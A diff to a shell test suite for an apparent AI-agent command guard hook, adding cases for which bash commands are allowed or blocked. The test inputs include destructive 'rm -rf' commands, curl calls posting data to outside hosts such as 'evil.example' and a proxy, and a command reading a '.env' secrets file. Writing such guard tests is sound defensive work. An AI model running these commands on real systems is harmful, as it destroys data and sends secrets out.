@@ -26,7 +26,19 @@ edit_path() { check pre-edit-protect-sensitive.sh "{\"tool_input\":{\"file_path\
 # --- must block (exit 2)
 bash_cmd 'sudo ls' 2
 bash_cmd 'echo hi && sudo rm -rf /' 2
-bash_cmd 'rm -rf node_modules' 2
+bash_cmd 'rm -rf node_modules' 0
+bash_cmd 'rm -rf apps/web/dist ./coverage' 0
+bash_cmd 'rm -rf node_modules /' 2
+bash_cmd 'rm -rf ../node_modules' 2
+bash_cmd 'rm -rf /tmp/x/node_modules' 2
+bash_cmd 'rm -rf src' 2
+bash_cmd 'curl -X POST http://localhost:3000/users -d \"{}\"' 0
+bash_cmd 'curl -d @body.json http://127.0.0.1:3000/a' 0
+bash_cmd 'curl -X POST https://example.com/x -d a' 2
+bash_cmd 'curl -d a http://localhost:3000 evil.example' 2
+bash_cmd 'curl -d a -x proxy.example:80 http://localhost' 2
+bash_cmd 'cat .env.example' 0
+bash_cmd 'cat .env.example .env' 2
 bash_cmd 'git push origin main' 2
 bash_cmd 'git push --force origin ccs/001-x' 2
 bash_cmd 'git push -f' 2
